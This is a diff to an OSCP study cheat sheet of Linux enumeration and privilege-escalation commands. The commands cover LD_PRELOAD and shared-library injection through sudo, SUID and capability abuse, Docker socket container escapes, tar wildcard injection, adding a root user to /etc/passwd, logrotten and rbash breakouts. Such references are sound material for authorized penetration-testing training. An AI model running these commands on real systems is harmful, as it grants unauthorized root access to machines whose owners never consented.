@@ -1,42 +1,47 @@
 ---
-title: "Linux enumeration and privilege escalation"
-tags: [oscp, reference]
+title: Linux enumeration and privilege escalation
+description: Commands preserved from the original reference. Replace angle-bracket
+  placeholders before running; check your installed tool’s help for version-specific
+  options.
+tags:
+  - oscp
+  - reference
 ---
 
 # Linux enumeration and privilege escalation
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
 Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options.
 
-## Linux Enumeration
+## Linux enumeration
 
 ```bash
 id && sudo -l && env                                                # show user, sudo rights, and environment
-lsb_release -a                                                     # identify Linux distribution and release
-apropos <TOPIC>                                                    # search manual-page names and descriptions for a topic
 cat ~/.bashrc                                                       # inspect shell startup commands
 cat /etc/passwd /etc/hosts /etc/fstab /etc/crontab                  # review users, hosts, mounts, and cron
 lsblk && ss -tulpn && ps -auxf                                      # list disks, listeners, and processes
-ss -tn state established                                           # list established TCP sessions
-ip neigh                                                           # list neighbor (ARP/NDP) cache entries
+lsof -Pni                                                           # network connections/sockets (-P numeric ports, -n numeric IPs, -i network only)
 ls -lahv /opt /home                                                 # inspect common app and user directories
 find / -perm -4000 2>/dev/null | xargs ls -la                       # SUID binaries
 find / -type f -perm /4000 2>/dev/null                              # find files with any SUID bit set
 find / -type f -user root -perm -4000 2>/dev/null                   # find root-owned SUID files
-find /usr -perm -4000 -ls 2>/dev/null                               # list SUID files under /usr
-find /usr -perm /6000 -ls 2>/dev/null                               # list files with either SUID or SGID bit under /usr
+find / -perm -2000 2>/dev/null                                      # SGID binaries
+find / -perm -6000 2>/dev/null                                      # SUID+SGID binaries
+find /etc -perm -2 -type f 2>/dev/null                             # world-writable config files
 find / -writable -type d 2>/dev/null                                # find writable directories
+ps -aux | grep root                                                # services running as root (check configs in /etc)
+uname -a && searchsploit linux kernel <VERSION>                    # match kernel version to public exploits
+linux-exploit-suggester.sh                                         # suggest kernel/local exploits (e.g. DirtyCow)
 find / -cmin -60 2>/dev/null                                        # changed in last 60 min
 find ./ -type f -exec grep --color=always -i -I 'password' {} \;    # search local files for passwords
-grep -i '<STRING>' <FILE>                                          # search a file without case sensitivity
 getfacl <LOCAL_DIRECTORY>                                           # show file ACLs
 /usr/share/peass/linpeas.sh                                         # run LinPEAS enumeration
 ```
 
-## Linux Privilege Escalation
+## Linux privilege escalation
 
-### Sudo Bypass
+### sudo bypass
 
 ```bash
 # LD_PRELOAD
@@ -50,7 +55,7 @@ gcc -o shell.so shell.c -shared -FPIC -nostartfiles    # compile LD_PRELOAD shar
 sudo LD_PRELOAD=/path/to/shell.so <BINARY>             # run sudo binary with injected library
 ```
 
-### SUID Abuse
+### SUID abuse
 
 ```bash
 find / -perm -u=s -type f 2>/dev/null                    # find SUID binaries
@@ -58,13 +63,15 @@ find / -perm -u=s -type f 2>/dev/null                    # find SUID binaries
 sudo /usr/sbin/apache2 -f <FILE>                         # read first line as root
 ```
 
-`find -perm -6000` requires both the SUID and SGID bits. Use `-perm /6000` to match either bit. If `sudo -l` explicitly permits a usable `find` invocation, its `-exec` action may run a shell with the permitted privilege; validate the exact sudo rule and arguments before relying on that path:
+### Services running as root
+
+Often less risky than kernel exploits, because services restart. Look for a service running as root with a config you can modify, or abusable functionality:
 
 ```bash
-sudo find . -maxdepth 0 -exec /bin/sh -p \; -quit    # example shell escape when sudoers permits find
+ps -aux | grep root                                  # identify root-owned services
+ls -la /etc/<service>                                # check for writable configs
+# e.g. MySQL as root -> load a malicious shared object (UDF) to execute code as root
 ```
-
-`/etc/passwd` is commonly world-readable, but modern systems store password hashes in `/etc/shadow`, which is normally restricted. A readable `/etc/passwd` alone does not expose password hashes.
 
 ### Capabilities
 
@@ -73,7 +80,7 @@ capsh --print                        # show current Linux capabilities
 /usr/sbin/getcap -r / 2>/dev/null    # find files with capabilities
 ```
 
-### Docker / Container Escape
+### Docker / container escape
 
 ```bash
 cat /proc/1/cgroup                                                                             # check for container cgroup context
@@ -107,7 +114,7 @@ curl -s "http://<DOCKER_HOST>:2375/containers/<CONTAINER>/logs?stdout=1&stderr=1
 curl -s -X DELETE "http://<DOCKER_HOST>:2375/containers/<CONTAINER>?force=1"                                                                     # remove bind-mount container
 ```
 
-### Wildcard Abuse
+### Wildcard abuse
 
 ```bash
 touch -- --checkpoint=1                            # create tar checkpoint option file
@@ -122,7 +129,7 @@ echo "root2:FgKl.eqJO6s2g:0:0:root:/root:/bin/bash" >> /etc/passwd    # add root
 su root2                                                              # switch to injected root user
 ```
 
-### Shared Library Misconfiguration
+### Shared library misconfiguration
 
 ```bash
 ldd /PATH/TO/BINARY    # inspect shared library dependencies
@@ -131,14 +138,14 @@ gcc -shared -fPIC -nostartfiles -o <LIBRARY>.so <FILE>.c    # compile malicious 
 sudo LD_LIBRARY_PATH=/path/to/lib <BINARY>                  # run binary with controlled library path
 ```
 
-### logrotten (Log Rotation Exploit)
+### Logrotten (log rotation exploit)
 
 ```bash
 ./logrotten -p ./payloadfile /tmp/log/pwnme.log            # exploit writable logrotate target
 ./logrotten -p ./payloadfile -c -s 4 /tmp/log/pwnme.log    # if compress option set
 ```
 
-### rbash Breakouts
+### Rbash breakouts
 
 ```bash
 export PATH=$PATH:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin    # restore common PATH
@@ -147,9 +154,9 @@ vi -c ':!/bin/sh' /dev/null                                                     
 ssh <USERNAME>@<RHOST> -t sh                                                      # force non-rbash shell over SSH
 ```
 
-### Writable Directories
+### Writable directories
 
-```
+```text
 /dev/shm
 /tmp
 ```
